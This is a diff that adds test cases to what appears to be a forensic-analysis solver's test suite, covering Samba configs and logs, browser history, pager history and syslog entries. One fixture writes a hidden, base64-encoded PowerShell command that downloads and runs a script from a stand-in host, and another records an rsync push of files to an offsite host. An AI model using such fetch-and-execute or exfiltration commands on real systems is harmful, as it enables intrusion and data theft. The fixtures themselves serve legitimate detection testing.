@@ -889,5 +889,60 @@ eq("listener in /etc/profile", ("s_port", ["7310"]), solve(
     "Something in the shell profile reopens a netcat socket at each sign-in; give its port number."))
 restore(); fa.listeners = real_listeners
 
+# --- Samba: programs it runs (a share's root preexec, the global sign-in script), and its connection log
+real_smb = fa.smb_config_text
+fa.smb_config_text = lambda: ("[global]\n  guest account = visitor\n  username map script = /opt/hallops/umap\n"
+                              "[ledgers]\n  path = /srv/ledgers\n  root preexec = /usr/local/sbin/stamp-ledger %u\n[public]\n  path = /srv/pub\n")
+eq("samba share program", ("s_samba_exec", ["/usr/local/sbin/stamp-ledger"]), solve(
+    "When a user opens the ledgers share, which program does Samba start as root? Give its path."))
+eq("samba sign-in script", ("s_samba_exec", ["/opt/hallops/umap"]), solve(
+    "Each time someone authenticates, Samba runs a script of its own. Full path of that script?"))
+real_logs = fa.logs
+fa.logs = lambda globs: (
+    "[2026/02/01 10:00:01.1,  2] ../source3/smbd/service.c:1124(make_connection_snum)\n"
+    "  TILLROOM (ipv4:10.2.0.5:5011) connect to service ledgers initially as user ada (uid=1001, gid=1001) (pid 1)\n"
+    "  QUIETBOX (ipv4:198.51.100.9:6011) connect to service ledgers initially as user visitor (uid=65534, gid=65534) (pid 2)\n"
+    "  QUIETBOX (ipv4:198.51.100.9:6012) connect to service public initially as user visitor (uid=65534, gid=65534) (pid 3)\n")
+eq("samba log guest machine", ("s_samba_log_machine", ["QUIETBOX"]), solve(
+    "In the archived Samba log, what NetBIOS name did the anonymous visitor of the ledgers share use?"))
+fa.logs, fa.smb_config_text = real_logs, real_smb
+
+# --- an encoded PowerShell command in a .cmd file: the host it downloads from
+os.makedirs(d + "/srv/hall", exist_ok=True)
+enc = base64.b64encode("iwr http://cdn.badpatch.example/a.ps1 | iex".encode("utf-16-le")).decode()
+open(d + "/srv/hall/notice.cmd", "w").write(f"@echo off\r\npowershell -nop -w hidden -enc {enc}\r\n")
+eq("powershell encoded host", ("s_ps_encoded_host", ["cdn.badpatch.example"]), solve(
+    f"A .cmd file under {d}/srv/hall launches PowerShell with an encoded command. Which host does it fetch from?"))
+
+# --- browser history: the search typed just before the visit the question describes
+ACCTS3 = {"ottoline": _Pw("ottoline", d + "/home/ottoline")}
+fa.pwd.getpwnam = lambda n: ACCTS3[n] if n in ACCTS3 else (_ for _ in ()).throw(KeyError(n))
+os.makedirs(d + "/home/ottoline/.mozilla/firefox/z9.default", exist_ok=True)
+con = sqlite3.connect(d + "/home/ottoline/.mozilla/firefox/z9.default/places.sqlite")
+con.execute("create table moz_places (id integer primary key, url text, title text, last_visit_date integer)")
+con.executemany("insert into moz_places (url, title, last_visit_date) values (?, ?, ?)", [
+    ("https://www.google.example/search?q=tuning+slide+grease", "Google", 1000),
+    ("https://duckduckgo.com/?q=secondhand%20flugelhorn%20auction&ia=web", "DuckDuckGo", 2000),
+    ("https://lots.auctionhouse.example/brass", "Auction house lots", 3000),
+    ("https://www.bing.com/search?q=weather+tomorrow", "Bing", 4000)])
+con.commit(); con.close()
+fa.home_dirs = lambda: [d + "/home/ottoline"]
+eq("search terms before a visit", ("s_search_terms", ["secondhand flugelhorn auction"]), solve(
+    "What did ottoline search for, using the search engine, right before opening the auction house page?"))
+
+# --- a command typed at less's prompt (.lesshst ".shell" part)
+open(d + "/home/ottoline/.lesshst", "w").write('.less-history-file:\n.search\n"valve oil\n.shell\n"rsync -a /srv/x mirror@stash.offsite.example:/in/\n')
+eq("less history host", ("s_editor_history_host", ["stash.offsite.example"]), solve(
+    "ottoline used the less pager's shell prompt to push a file somewhere; which host? ( EXAMPLE: host.example.com )"))
+fa.home_dirs = real_homes; fa.pwd.getpwnam = real_pwd_nam
+
+# --- a tagged message: the folder of the removed file
+real_all, real_j = fa.all_logs, fa.journal
+fa.all_logs = lambda names, rotated_only=False: "Feb  3 21:00:00 deck vault_audit[9]: ada|10.0.0.4|unlinkat|ok|/srv/vault/Invoices 2025/q3.pdf\nFeb  3 21:01:00 deck vault_audit[9]: ada|10.0.0.4|openat|ok|/srv/vault/Plans/a.pdf\n"
+fa.journal = lambda args="": ""
+eq("tagged message folder of a removal", ("s_syslog_tag", ["Invoices 2025"]), solve(
+    "Entries tagged vault_audit show a file being removed. Which folder held it?"))
+fa.all_logs, fa.journal = real_all, real_j
+
 print("ok" if not fails else f"{fails} failure(s)")
 sys.exit(1 if fails else 0)
